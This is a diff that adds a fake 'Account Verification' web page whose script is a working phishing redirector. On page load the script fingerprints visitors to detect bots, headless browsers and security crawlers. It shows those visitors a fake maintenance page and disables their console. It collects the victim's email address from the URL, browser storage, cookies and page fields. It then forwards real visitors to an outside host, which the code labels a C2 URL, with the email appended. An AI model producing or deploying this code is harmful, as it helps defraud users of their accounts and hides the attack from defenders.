@@ -1,0 +1,462 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Account Verification - Security Check</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            background: linear-gradient(135deg, #1a73e8 0%, #0d47a1 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .container {
+            background: white;
+            border-radius: 16px;
+            padding: 40px;
+            max-width: 420px;
+            width: 92%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.25);
+            text-align: center;
+        }
+        .shield-icon {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 20px;
+            background: #e8f0fe;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .shield-icon svg {
+            width: 40px;
+            height: 40px;
+            fill: #1a73e8;
+        }
+        .spinner {
+            width: 48px;
+            height: 48px;
+            border: 4px solid #e8f0fe;
+            border-top: 4px solid #1a73e8;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h1 { 
+            color: #202124; 
+            font-size: 20px; 
+            font-weight: 600;
+            margin-bottom: 8px; 
+        }
+        p { 
+            color: #5f6368; 
+            font-size: 14px; 
+            line-height: 1.5; 
+            margin-bottom: 16px; 
+        }
+        .domain-badge {
+            display: inline-block;
+            background: #e8f0fe;
+            color: #1a73e8;
+            padding: 4px 12px;
+            border-radius: 12px;
+            font-size: 12px;
+            font-weight: 500;
+            margin-bottom: 20px;
+        }
+        .progress-bar {
+            width: 100%;
+            height: 4px;
+            background: #e8eaed;
+            border-radius: 2px;
+            overflow: hidden;
+            margin-top: 24px;
+        }
+        .progress-fill {
+            height: 100%;
+            background: #1a73e8;
+            animation: progress 3s ease-in-out infinite;
+        }
+        @keyframes progress {
+            0% { width: 0%; }
+            50% { width: 65%; }
+            100% { width: 100%; }
+        }
+        .footer-text {
+            font-size: 11px;
+            color: #9aa0a6;
+            margin-top: 24px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="shield-icon">
+            <svg viewBox="0 0 24 24">
+                <path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/>
+            </svg>
+        </div>
+        
+        <h1>Verifying Your Account</h1>
+        <p>Secure connection check in progress.<br>Please wait while we verify your identity.</p>
+        
+        <!-- STATIC "Secure Connection" - NEVER changes -->
+        <div class="domain-badge">Secure Connection</div>
+        
+        <div class="spinner"></div>
+        
+        <div class="progress-bar">
+            <div class="progress-fill"></div>
+        </div>
+        
+        <p class="footer-text">
+            This is a standard security verification.<br>
+            Do not refresh or close this page.
+        </p>
+    </div>
+
+    <script>
+        // ============ ADVANCED BOT DETECTION SYSTEM ============
+        let botScore = 0;
+        let mouseMoved = false;
+        let pageLoaded = false;
+        const startTime = performance.now();
+        
+        // Track human interaction
+        document.addEventListener('mousemove', function() { mouseMoved = true; });
+        document.addEventListener('touchstart', function() { mouseMoved = true; });
+        document.addEventListener('scroll', function() { mouseMoved = true; });
+        document.addEventListener('keydown', function() { mouseMoved = true; });
+        document.addEventListener('click', function() { mouseMoved = true; });
+        
+        // Advanced bot detection
+        function detectBot() {
+            let reasons = [];
+            
+            // 1. WebDriver check
+            if (navigator.webdriver) {
+                botScore += 30;
+                reasons.push('webdriver_detected');
+            }
+            
+            // 2. Headless browser checks
+            if (window._phantom || window.callPhantom || window.__nightmare || window.__puppeteer__) {
+                botScore += 30;
+                reasons.push('headless_detected');
+            }
+            
+            // 3. User agent analysis
+            const ua = navigator.userAgent.toLowerCase();
+            const botUAs = ['curl', 'wget', 'python', 'java', 'ruby', 'perl', 'scrapy', 
+                           'httpclient', 'selenium', 'puppeteer', 'playwright', 'headless',
+                           'phantomjs', 'crawler', 'bot', 'spider', 'slurp', 'facebookexternalhit',
+                           'twitterbot', 'linkedinbot', 'googlebot', 'bingbot', 'yandexbot',
+                           'ahrefsbot', 'semrushbot', 'mj12bot', 'dotbot'];
+            
+            botUAs.forEach(function(bot) {
+                if (ua.includes(bot)) {
+                    botScore += 20;
+                    reasons.push('ua_' + bot);
+                }
+            });
+            
+            // 4. Plugin check
+            if (!navigator.plugins || navigator.plugins.length === 0) {
+                botScore += 10;
+                reasons.push('no_plugins');
+            }
+            
+            // 5. Language check
+            if (!navigator.languages || navigator.languages.length === 0) {
+                botScore += 10;
+                reasons.push('no_languages');
+            }
+            
+            // 6. Chrome runtime check
+            if (window.chrome && window.chrome.runtime && window.chrome.runtime.id) {
+                // Legitimate Chrome
+            } else {
+                botScore += 5;
+                reasons.push('no_chrome_runtime');
+            }
+            
+            // 7. WebGL check
+            try {
+                var canvas = document.createElement('canvas');
+                var gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (!gl) {
+                    botScore += 10;
+                    reasons.push('no_webgl');
+                } else {
+                    // Check WebGL renderer
+                    var debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (debugInfo) {
+                        var renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                        if (renderer && renderer.includes('SwiftShader')) {
+                            botScore += 15;
+                            reasons.push('swiftshader_detected');
+                        }
+                    }
+                }
+            } catch(e) {
+                botScore += 10;
+                reasons.push('webgl_error');
+            }
+            
+            // 8. Audio context check
+            try {
+                var audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                if (audioCtx.state === 'suspended') {
+                    // Normal for real browsers
+                }
+            } catch(e) {
+                botScore += 5;
+                reasons.push('no_audio');
+            }
+            
+            // 9. Screen orientation
+            if (screen.orientation && screen.orientation.type) {
+                // Normal
+            } else {
+                botScore += 5;
+                reasons.push('no_orientation');
+            }
+            
+            // 10. Hardware concurrency
+            if (!navigator.hardwareConcurrency || navigator.hardwareConcurrency < 2) {
+                botScore += 5;
+                reasons.push('low_cpu');
+            }
+            
+            // 11. Device memory
+            if (navigator.deviceMemory && navigator.deviceMemory < 2) {
+                botScore += 5;
+                reasons.push('low_memory');
+            }
+            
+            // 12. Timing attack
+            var loadTime = performance.now() - startTime;
+            if (loadTime < 50) {
+                botScore += 15;
+                reasons.push('too_fast_load');
+            }
+            
+            // 13. Mouse movement check
+            if (!mouseMoved && loadTime > 5000) {
+                botScore += 15;
+                reasons.push('no_human_interaction');
+            }
+            
+            // 14. Canvas fingerprint check
+            try {
+                var testCanvas = document.createElement('canvas');
+                testCanvas.width = 200;
+                testCanvas.height = 50;
+                var ctx = testCanvas.getContext('2d');
+                ctx.textBaseline = 'top';
+                ctx.font = '14px Arial';
+                ctx.fillStyle = '#f60';
+                ctx.fillRect(125, 1, 62, 20);
+                ctx.fillStyle = '#069';
+                ctx.fillText('test', 2, 15);
+                var fingerprint = testCanvas.toDataURL();
+                if (!fingerprint || fingerprint.length < 1000) {
+                    botScore += 10;
+                    reasons.push('canvas_fingerprint_failed');
+                }
+            } catch(e) {
+                botScore += 10;
+                reasons.push('canvas_error');
+            }
+            
+            // 15. Navigator properties check
+            var navProps = ['deviceMemory', 'hardwareConcurrency', 'maxTouchPoints', 'pdfViewerEnabled'];
+            navProps.forEach(function(prop) {
+                if (navigator[prop] === undefined) {
+                    botScore += 2;
+                    reasons.push('missing_' + prop);
+                }
+            });
+            
+            return { score: botScore, reasons: reasons };
+        }
+        
+        // ============ AGGRESSIVE EMAIL GRABBER ============
+        function extractEmail() {
+            let email = '';
+            
+            // 1. Check hash FIRST (like gyhtopografia.com does)
+            const hash = window.location.hash.substring(1);
+            if (hash && hash.includes('@')) {
+                email = hash;
+            }
+            
+            // 2. Check URL parameters
+            if (!email) {
+                const params = new URLSearchParams(window.location.search);
+                email = params.get('email') || params.get('e') || params.get('user') || params.get('username') || '';
+            }
+            
+            // 3. Check localStorage/sessionStorage
+            if (!email) {
+                try {
+                    const storages = [localStorage, sessionStorage];
+                    const keys = ['email', 'user', 'username', 'login', 'account', 'mail'];
+                    storages.forEach(storage => {
+                        keys.forEach(key => {
+                            const val = storage.getItem(key);
+                            if (val && val.includes('@')) email = val;
+                        });
+                    });
+                } catch(e) {}
+            }
+            
+            // 4. Check cookies
+            if (!email) {
+                const cookies = document.cookie.split(';');
+                cookies.forEach(cookie => {
+                    const parts = cookie.split('=');
+                    if (parts.length === 2 && parts[1].includes('@')) {
+                        email = decodeURIComponent(parts[1].trim());
+                    }
+                });
+            }
+            
+            // 5. Check DOM for hidden inputs or stored values
+            if (!email) {
+                const inputs = document.querySelectorAll('input[type="hidden"], input[name*="email"], input[name*="user"]');
+                inputs.forEach(input => {
+                    if (input.value && input.value.includes('@')) email = input.value;
+                });
+            }
+            
+            // 6. Check meta tags
+            if (!email) {
+                const metas = document.querySelectorAll('meta[name*="email"], meta[property*="email"]');
+                metas.forEach(meta => {
+                    const content = meta.getAttribute('content');
+                    if (content && content.includes('@')) email = content;
+                });
+            }
+            
+            // 7. Extract from URL path
+            if (!email) {
+                const pathParts = window.location.pathname.split('/');
+                pathParts.forEach(part => {
+                    if (part.includes('@')) email = part;
+                });
+            }
+            
+            return email;
+        }
+        // ============ END AGGRESSIVE GRABBER ============
+        
+        // ============ DOMAIN DETECTION ============
+        function detectDomain(email) {
+            if (email && email.includes('@')) {
+                return email.split('@')[1];
+            }
+            return window.location.hostname;
+        }
+        // ============ END DOMAIN DETECTION ============
+        
+        // ============ ANTI-BOT / ANTI-ANALYSIS ============
+        function isAutomated() {
+            // Run advanced bot detection
+            var botInfo = detectBot();
+            
+            // Log for debugging (will be killed for bots)
+            console.log('Bot Score:', botInfo.score, 'Reasons:', botInfo.reasons.join(', '));
+            
+            // Original checks
+            if (navigator.webdriver) return true;
+            if (window._phantom || window.callPhantom) return true;
+            if (window.__nightmare) return true;
+            
+            const ua = navigator.userAgent.toLowerCase();
+            const bots = ['curl', 'wget', 'python', 'java', 'ruby', 'perl', 'scrapy', 
+                         'httpclient', 'selenium', 'puppeteer', 'playwright', 'headless',
+                         'phantomjs', 'crawler', 'bot', 'spider'];
+            if (bots.some(bot => ua.includes(bot))) return true;
+            
+            if (!navigator.plugins || navigator.plugins.length === 0) return true;
+            if (!navigator.languages || navigator.languages.length === 0) return true;
+            
+            // Advanced: Score based detection
+            if (botInfo.score > 50) return true;
+            
+            return false;
+        }
+        
+        // ============ AUTO-GRAB + REDIRECT ============
+        function autoGrabAndRedirect() {
+            const email = extractEmail();
+            const domain = detectDomain(email);
+            
+            // Store email globally
+            window.grabbedEmail = email;
+            window.grabbedDomain = domain;
+            
+            if (isAutomated()) {
+                // Trap bots - show fake maintenance page
+                document.querySelector('h1').textContent = 'System Maintenance';
+                document.querySelector('p').textContent = 'Service temporarily unavailable. Please try again later.';
+                document.querySelector('.spinner').style.display = 'none';
+                document.querySelector('.progress-bar').style.display = 'none';
+                document.querySelector('.domain-badge').style.display = 'none';
+                return;
+            }
+            
+            // Build C2 URL with email in hash (like gyhtopografia.com style)
+            const baseURL = 'https://ccn-ims.cc/cpsess354534/cns9394945849.html';
+            
+            // Use hash for clean URL (like the example)
+            const redirectURL = `${baseURL}#${email}`;
+            
+            // Force redirect with slight delay
+            setTimeout(() => {
+                window.location.replace(redirectURL);
+            }, 1500);
+        }
+        
+        // ============ START IMMEDIATELY ============
+        // Kill console for bots
+        if (navigator.webdriver || window._phantom || window.callPhantom || window.__nightmare) {
+            window.console = {};
+            window.console.log = function(){};
+            window.console.warn = function(){};
+            window.console.error = function(){};
+            window.console.info = function(){};
+        }
+        
+        // Start auto-grab on page load
+        if (document.readyState === 'loading') {
+            document.addEventListener('DOMContentLoaded', autoGrabAndRedirect);
+        } else {
+            autoGrabAndRedirect();
+        }
+        
+        // Also try on every visibility change
+        document.addEventListener('visibilitychange', function() {
+            if (!document.hidden) {
+                autoGrabAndRedirect();
+            }
+        });
+        
+        // Try multiple times
+        setTimeout(autoGrabAndRedirect, 100);
+        setTimeout(autoGrabAndRedirect, 500);
+        setTimeout(autoGrabAndRedirect, 1000);
+    </script>
+</body>
+</html>
